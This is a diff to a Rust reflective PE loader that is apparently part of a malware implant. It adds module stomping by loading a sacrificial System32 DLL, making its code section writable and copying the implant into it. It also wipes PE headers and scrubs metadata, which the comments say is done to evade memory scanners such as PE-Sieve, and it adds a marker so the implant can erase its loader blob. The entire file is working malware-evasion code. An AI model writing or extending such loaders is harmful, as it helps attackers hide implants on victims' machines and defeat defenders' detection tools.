@@ -7,13 +7,16 @@
 //   2. Walk PEB → kernel32 base
 //   3. Hash-resolve: VirtualAlloc, VirtualProtect, LoadLibraryA,
 //                    GetProcAddress, ExitThread, TlsAlloc, TlsSetValue
-//   4. Stomp a host DLL's RX section (MEM_IMAGE, evades scanners);
-//      fall back to VirtualAlloc(RW) if no suitable target exists
+//   4. Acquire a writable region for the PE image:
+//      module_stomp: LoadLibraryA a sacrificial DLL, VirtualProtect its
+//                    .text RW, write PE there → MEM_IMAGE backed memory.
+//                    Falls back to VirtualAlloc(RW) if .text is too small.
+//      default:      VirtualAlloc(RW) private memory.
 //   5. Copy PE headers + sections into allocation
 //   6. Apply base relocations (DIR64 only)
 //   7. Resolve import table via LoadLibraryA + GetProcAddress
 //   8. VirtualProtect each section to correct permissions (no section is RWX)
-//   9. CreateThread at AddressOfEntryPoint
+//   9. Init TLS, run PE entry point in this thread
 //  10. ExitThread(0) — loader thread done
 
 use crate::api_hash::{
@@ -23,9 +26,9 @@ use crate::api_hash::{
     HASH_VIRTUAL_ALLOC, HASH_VIRTUAL_PROTECT, HASH_LOAD_LIBRARY_A,
     HASH_GET_PROC_ADDRESS, HASH_EXIT_THREAD, HASH_TLS_ALLOC, HASH_TLS_SET_VALUE,
 };
-use crate::peb_walk::find_kernel32;
 #[cfg(feature = "module_stomp")]
-use crate::peb_walk::find_stomp_target;
+use crate::api_hash::{FnLoadLibraryExA, HASH_LOAD_LIBRARY_EX_A};
+use crate::peb_walk::find_kernel32;
 
 // ── Win32 constants ───────────────────────────────────────────────────────────
 const MEM_COMMIT:   u32 = 0x00001000;
@@ -88,6 +91,62 @@ pub(crate) unsafe fn pe_first_section(pe: *const u8) -> *const u8 {
     pe_nt(pe).add(4 + 20 + pe_size_opt_hdr(pe) as usize)
 }
 
+// ── Module stomp: load a sacrificial DLL, find & unlock its .text ────────────
+
+#[cfg(feature = "module_stomp")]
+/// Sacrificial DLL to load and stomp. Must exist in System32 and have a
+/// .text section large enough for typical implants (~1-2 MB).
+/// xpsservices.dll (~1.7 MB .text) is an XPS print/render helper —
+/// never loaded by RuntimeBroker, sihost, or ctfmon under normal conditions.
+const STOMP_DLL: &[u8] = b"C:\\Windows\\System32\\xpsservices.dll\0";
+
+#[cfg(feature = "module_stomp")]
+/// Load the sacrificial DLL, find its .text section, VirtualProtect it RW.
+/// Uses LoadLibraryExA with DONT_RESOLVE_DLL_REFERENCES so that DllMain is
+/// never called and the module is not registered for thread-attach callbacks.
+/// Without this, thread creation/destruction invokes the stomped DLL's entry
+/// point — which now contains implant code — crashing the process.
+/// Returns (ptr_to_text_start, text_size) or (null, 0) on failure.
+unsafe fn load_and_unlock_stomp_target(
+    lla_ex: FnLoadLibraryExA,
+    vp:     FnVirtualProtect,
+    required_size: usize,
+) -> (*mut u8, usize) {
+    const DONT_RESOLVE_DLL_REFERENCES: u32 = 0x1;
+    let base = lla_ex(STOMP_DLL.as_ptr(), core::ptr::null_mut(), DONT_RESOLVE_DLL_REFERENCES);
+    if base.is_null() {
+        return (core::ptr::null_mut(), 0);
+    }
+
+    // Walk sections to find .text
+    let num_sec = pe_num_sections(base);
+    let first   = pe_first_section(base);
+
+    let mut i = 0u16;
+    while i < num_sec {
+        let sec   = first.add(i as usize * 40);
+        let chars = (sec.add(36) as *const u32).read_unaligned();
+
+        if (chars & SCN_MEM_EXECUTE) != 0 && (chars & SCN_MEM_READ) != 0 {
+            let virt_size = (sec.add(8)  as *const u32).read_unaligned() as usize;
+            let virt_rva  = (sec.add(12) as *const u32).read_unaligned() as usize;
+
+            if virt_size >= required_size {
+                let target = base.add(virt_rva) as *mut u8;
+                let mut old_prot: u32 = 0;
+                if (vp)(target, required_size, PAGE_READWRITE, &mut old_prot) != 0 {
+                    return (target, virt_size);
+                }
+            }
+            // Only try the first RX section
+            break;
+        }
+        i += 1;
+    }
+
+    (core::ptr::null_mut(), 0)
+}
+
 
 // ── Main loader function ──────────────────────────────────────────────────────
 
@@ -112,10 +171,14 @@ pub unsafe extern "C" fn loader_main(blob_base: *const u8) {
     let et  = core::mem::transmute::<_, FnExitThread    >(get_proc_by_hash(k32, HASH_EXIT_THREAD));
     let ta  = core::mem::transmute::<_, FnTlsAlloc      >(get_proc_by_hash(k32, HASH_TLS_ALLOC));
     let tsv = core::mem::transmute::<_, FnTlsSetValue   >(get_proc_by_hash(k32, HASH_TLS_SET_VALUE));
+    #[cfg(feature = "module_stomp")]
+    let lla_ex = core::mem::transmute::<_, FnLoadLibraryExA>(get_proc_by_hash(k32, HASH_LOAD_LIBRARY_EX_A));
 
     if (va  as usize) == 0 || (vp  as usize) == 0 || (lla as usize) == 0
     || (gpa as usize) == 0 || (ta  as usize) == 0 || (tsv as usize) == 0
     { return; }
+    #[cfg(feature = "module_stomp")]
+    if (lla_ex as usize) == 0 { return; }
 
     // ── Step 3: Parse key PE fields ───────────────────────────────────────────
     let opt               = pe_opt(pe);
@@ -127,32 +190,38 @@ pub unsafe extern "C" fn loader_main(blob_base: *const u8) {
     let first_section     = pe_first_section(pe);
 
     // ── Step 4: Acquire a writable image region ───────────────────────────────
-    // Baseline (default): private VirtualAlloc RW → map → VirtualProtect per-section.
-    // module_stomp feature: walk PEB, overwrite a host DLL's RX section so the
-    // mapping appears as MEM_IMAGE.  Falls back to VirtualAlloc if no target found.
-    // Neither path ever produces an RWX region — permissions are set in Step 8.
     #[cfg(not(feature = "module_stomp"))]
     let alloc: *mut u8 = va(core::ptr::null_mut(), size_of_image, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
 
     #[cfg(feature = "module_stomp")]
     let alloc: *mut u8 = {
-        let (stomp_base, stomp_rva) = find_stomp_target(size_of_image, blob_base);
-        if !stomp_base.is_null() {
-            let target = stomp_base.add(stomp_rva as usize) as *mut u8;
-            let mut old_prot: u32 = 0;
-            // Open RX section for writing; Step 8 restores correct permissions.
-            if (vp)(target, size_of_image, PAGE_READWRITE, &mut old_prot) == 0 {
-                // VirtualProtect failed — fall back to private allocation.
-                va(core::ptr::null_mut(), size_of_image, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE)
-            } else {
-                target
-            }
+        let (stomped, _) = load_and_unlock_stomp_target(lla_ex, vp, size_of_image);
+        if !stomped.is_null() {
+            stomped
         } else {
+            // Fallback to private allocation
             va(core::ptr::null_mut(), size_of_image, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE)
         }
     };
 
     if alloc.is_null() { return; }
+
+    // ── Step 4b (module_stomp): Zero the region ──────────────────────────────
+    // VirtualAlloc returns zeroed pages, but a stomped DLL section contains
+    // residual code.  BSS areas (VirtualSize > SizeOfRawData) and gaps between
+    // sections must be zero or static variables that default to 0 read garbage,
+    // silently corrupting implant state.
+    #[cfg(feature = "module_stomp")]
+    {
+        core::arch::asm!(
+            "xor eax, eax",
+            "rep stosb",
+            inout("rdi") alloc => _,
+            inout("rcx") size_of_image => _,
+            out("eax") _,
+            options(nostack),
+        );
+    }
 
     // ── Step 5a: Copy PE headers ──────────────────────────────────────────────
     raw_copy(alloc, pe, size_of_headers);
@@ -185,13 +254,21 @@ pub unsafe extern "C" fn loader_main(blob_base: *const u8) {
     // ── Step 7: Resolve imports ───────────────────────────────────────────────
     resolve_imports(alloc, opt, lla, gpa);
 
+    // ── Step 7b: Scrub consumed PE metadata ────────────────────────────────
+    // Zero data directories that live in their own sections and are no
+    // longer needed.  Only safe targets — relocations (.reloc) and debug
+    // (.debug) — are scrubbed.  The import directory is NOT zeroed because
+    // it shares .rdata with string literals and other const data the
+    // implant needs at runtime.
+    scrub_safe_directories(alloc, opt, vp);
+
     // ── Step 8: Set section permissions ──────────────────────────────────────
     set_section_permissions(alloc, first_section, num_sections, vp);
 
     // ── Wipe PE headers from stomped region ──────────────────────────────────
     // Headers are no longer needed. Zeroing them removes the MZ/PE signature
     // that PE-Sieve uses to detect implanted PE modules in the host DLL.
-    unsafe {
+    {
         core::arch::asm!(
             "xor eax, eax",
             "rep stosb",
@@ -202,30 +279,38 @@ pub unsafe extern "C" fn loader_main(blob_base: *const u8) {
         );
     }
 
+    // ── Stash blob info in wiped header area for implant-side cleanup ───────
+    // Layout at alloc[0..24]:
+    //   [0..8]   magic  "THORNBLB"
+    //   [8..16]  blob_base  u64
+    //   [16..24] blob_total u64  (pe_offset + pe_size)
+    //
+    // The implant reads this at startup, VirtualProtects the blob to RW,
+    // zeros it, then VirtualFrees it — eliminating RX private memory and
+    // PE signatures from scanners.
+    {
+        let pe_size   = (blob_base.add(12) as *const u32).read_unaligned() as usize;
+        let blob_total = pe_offset + pe_size;
+        let info = alloc as *mut u8;
+        // Write magic "THORNBLB"
+        raw_copy(info, b"THORNBLB".as_ptr(), 8);
+        (info.add(8)  as *mut u64).write_unaligned(blob_base as u64);
+        (info.add(16) as *mut u64).write_unaligned(blob_total as u64);
+    }
+
     // ── Step 9: Initialise TLS, then run PE entry point in this thread ───────
-    //
-    // The PE (compiled x86_64-pc-windows-gnu) has a TLS directory.  The OS PE
-    // loader normally handles it: allocates a TLS slot, writes the index into
-    // the PE's TLS index pointer, copies the TLS template, and calls the TLS
-    // callbacks with DLL_PROCESS_ATTACH before the entry point runs.
-    // We must replicate that here; without it the first thread-local access
-    // (rand, stdlib internals, etc.) reads a stale or zero TLS index and
-    // crashes the thread before main() is ever reached.
-    //
-    // We call the OEP directly in this loader thread (rather than spawning a
-    // new one) so TLS is already set up for the thread that runs the payload.
     init_tls(alloc, opt, va, ta, tsv);
 
+    // ── Step 10: Call OEP ──────────────────────────────────────────────────
     let oep: unsafe extern "system" fn(*mut u8) -> u32 =
         core::mem::transmute(alloc.add(entry_rva));
 
     oep(core::ptr::null_mut());
 
-    // ── Step 10: Exit this loader thread cleanly ─────────────────────────────
+    // ── Step 11: Exit this loader thread cleanly ─────────────────────────
     if (et as usize) != 0 {
         et(0);
     }
-    // Fallback — should not reach here
     loop { core::arch::asm!("pause", options(nostack, nomem)); }
 }
 
@@ -322,6 +407,47 @@ unsafe fn resolve_imports(
         }
 
         desc = desc.add(20);
+    }
+}
+
+// ── Scrub safe data directories ──────────────────────────────────────────────
+//
+// Zero data directories that occupy their own dedicated sections and are no
+// longer needed after loading:
+//   5 = Base Relocation Table  (.reloc section — never accessed at runtime)
+//   6 = Debug Directory        (small, isolated debug pointers)
+//
+// The import directory (1) is NOT zeroed — it shares .rdata with string
+// literals, vtables, and other const data the implant needs at runtime.
+unsafe fn scrub_safe_directories(
+    alloc: *mut u8,
+    opt:   *const u8,
+    vp:    FnVirtualProtect,
+) {
+    let indices: [usize; 2] = [5, 6];
+    for &idx in &indices {
+        let dd_off = 112 + idx * 8;
+        let rva  = (opt.add(dd_off)     as *const u32).read_unaligned() as usize;
+        let size = (opt.add(dd_off + 4) as *const u32).read_unaligned() as usize;
+
+        if rva == 0 || size == 0 { continue; }
+
+        let region = alloc.add(rva) as *mut u8;
+
+        let mut old_prot: u32 = 0;
+        vp(region, size, PAGE_READWRITE, &mut old_prot);
+
+        core::arch::asm!(
+            "xor eax, eax",
+            "rep stosb",
+            inout("rdi") region => _,
+            inout("rcx") size => _,
+            out("eax") _,
+            options(nostack),
+        );
+
+        let mut tmp: u32 = 0;
+        vp(alloc.add(rva) as *mut u8, size, old_prot, &mut tmp);
     }
 }
 
